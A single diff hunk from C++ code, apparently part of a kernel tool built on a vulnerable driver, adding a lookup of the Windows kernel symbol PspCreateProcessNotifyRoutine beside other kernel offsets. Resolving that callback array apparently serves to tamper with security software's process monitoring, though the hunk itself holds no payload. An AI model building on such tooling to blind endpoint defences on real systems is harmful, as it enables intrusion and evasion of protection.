@@ -78,6 +78,7 @@ bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
     RESOLVE_SYM("ZwTerminateThread", ZwTerminateThreadOffset);
     RESOLVE_SYM("MiGetPteAddress", MiGetPteAddress);
     RESOLVE_SYM("PsLoadedModuleList", PsLoadedModuleList);
+    RESOLVE_SYM("PspCreateProcessNotifyRoutine", PspCreateProcessNotifyRoutine);
 
 
     HMODULE ntdll = GetModuleHandleA("ntdll.dll");
